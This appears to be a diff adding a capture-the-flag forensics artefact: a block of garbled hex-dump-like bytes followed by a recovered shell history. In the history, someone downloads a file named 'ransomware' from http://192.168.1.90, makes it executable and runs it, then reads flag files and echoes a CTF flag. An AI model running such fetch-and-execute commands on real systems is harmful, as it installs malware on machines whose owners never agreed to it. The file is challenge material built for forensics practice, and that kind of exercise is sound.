@@ -1,0 +1,49 @@
+00000000: 4<)
+00000004: 5YX,1W
+00000018: ;*G
+00000022: UAEVY
+00000033: C8>
+00000038: TCP:^*
+00000047: >>NP
+00000059: 1?@VU^C
+00000068: 329
+00000082: *7#TR\!U)X
+00000100: -?@s<V
+00000107: @S/<A
+00000114: ]91-
+00000123: - .
+00000127: !o :4\
+00000141: 0;9
+00000148: ^WU;Z
+00000156: A&F
+00000164: -;f7h
+00000172: 0[P-
+00000182: &eG
+00000186: +8\A<8!\
+00000197: 93?e	P
+00000205: c'%	1@&q7[i
+00000222: Yh|
+00000226: 
+<@YBBq [i[]@<>
+00000246: +tL
+00000250: 1C&06Ji
+00000264: 7$R
+00000268: 68UJ_+Ywhoami
+ls
+wget http://192.168.1.90/ransomware
+chmod 777 ransomware 
+./ransomware 
+ls
+cat flag2.txt 
+cd reports/
+ls
+cat L00k_th3_history.txt 
+cat monthly_report.txt 
+echo "CTF{y0u_w1ll_n3v3r_c4tch_m3}"
+wget http://192.168.1.90/ransome.jpg
+ls
+cat script.sh 
+cd ..
+wget http://192.168.1.90/ransome.jpg
+exit
+
